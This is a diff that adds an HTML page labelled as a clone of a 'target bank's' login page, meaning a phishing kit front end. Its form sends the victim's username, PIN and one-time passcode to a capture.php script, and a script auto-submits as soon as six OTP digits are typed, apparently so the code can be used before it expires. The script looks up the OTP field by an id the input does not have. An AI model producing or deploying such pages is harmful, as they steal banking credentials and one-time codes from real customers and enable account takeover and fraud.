@@ -1,0 +1,28 @@
+<!-- index.html - Clone your target bank's login page -->
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Online Banking - Secure Login</title>
+    <link rel="stylesheet" href="styles.css"> <!-- Clone bank's CSS -->
+</head>
+<body>
+    <div class="login-container">
+        <form id="loginForm" action="capture.php" method="POST">
+            <input type="text" name="username" placeholder="Username" required>
+            <input type="password" name="pin" placeholder="PIN" maxlength="6" required>
+            <input type="text" name="otp" placeholder="OTP (sent to phone)" required>
+            <button type="submit">Login</button>
+        </form>
+        <div id="status"></div>
+    </div>
+    
+    <script>
+    // Auto-submit on OTP entry (common banking UX)
+    document.getElementById('otp').addEventListener('input', function(e) {
+        if (e.target.value.length === 6) {
+            document.getElementById('loginForm').submit();
+        }
+    });
+    </script>
+</body>
+</html>
